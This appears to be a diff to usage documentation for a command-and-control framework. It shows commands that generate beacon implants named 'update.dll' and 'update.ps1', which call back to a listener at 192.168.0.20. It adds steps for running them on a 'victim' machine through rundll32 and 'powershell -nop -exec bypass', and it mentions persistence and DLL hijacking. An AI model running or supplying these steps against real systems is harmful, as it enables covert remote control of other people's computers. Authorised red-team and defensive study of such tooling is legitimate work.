@@ -201,10 +201,10 @@ This payload can be used for persistence or DLL hijacking.
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f dll -o update.dll
 ``` 
 
-Victim: 
+To execute locally on the victim: 
 
 ```
-rundll32.exe update.dll,test
+C:\Users\lee\Downloads>rundll32 update.dll,x
 ```
 
 You will see a pop-up error message. If you click on OK, you will lose your beacon.  
@@ -214,6 +214,14 @@ Generate a secure static beacon in PowerShell format. Size: 3263906 bytes
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.ps1
+```
+
+To execute locally on the victim: 
+
+```
+C:\Users\lee>cd Downloads
+C:\Users\lee\Downloads>powershell -nop -exec bypass
+PS C:\Users\lee\Downloads>.\update.ps1
 ```
 
 Generate a secure static beacon in ShellCode format. Size: 661664 bytes
